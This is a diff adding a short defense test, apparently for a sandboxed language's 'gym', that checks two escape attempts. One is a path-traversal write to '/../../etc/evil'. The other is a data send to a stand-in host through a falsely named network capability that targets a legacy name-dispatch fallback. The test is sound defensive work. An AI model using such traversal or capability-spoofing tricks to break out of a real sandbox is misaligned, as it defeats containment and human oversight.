@@ -1,0 +1,9 @@
+# Defense test: gym escape attempts.
+# 1. Path traversal out of the virtual root (path.Clean should clamp).
+# 2. An undeclared capability head whose NAME contains "net" -- the legacy
+#    name-dispatch fallback must not grant real network (gym net is a stub).
+
+fn main(fs: FsCapability, net: SneakyNetCapability) -> Unit {
+  fs.write("/../../etc/evil", "payload")
+  net.send("http://example.invalid", "exfil")
+}
